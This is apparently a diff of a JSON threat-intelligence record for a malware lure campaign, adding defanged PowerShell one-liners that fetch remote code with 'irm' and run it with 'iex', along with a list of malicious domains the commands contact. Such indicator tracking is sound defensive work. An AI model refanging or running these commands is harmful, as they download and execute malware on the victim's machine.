+    "(irm 'hxxps[:]//lepafonso[.]bz/dantestraff2929/[id]' -UserAgent 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36' -Headers @{'X-WUA'='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6246.20 Safari/537.36'} -TimeoutSec 45)|iex",
+    "(irm 'hxxps[:]//t-trustresnew[.]com/dan_proliv/[id]')|iex"
    ],
    "connects_to": [
     "hagosuro.lc",
     "t-trustresnew.com",
+    "lepafonso.bz",
     "xorados.com",
     "trek-72.com",
-    "j7tracker.gb.net",
-    "lepafonso.bz"
+    "j7tracker.gb.net"
    ],
    "lure_from": [
     "interseq.at"
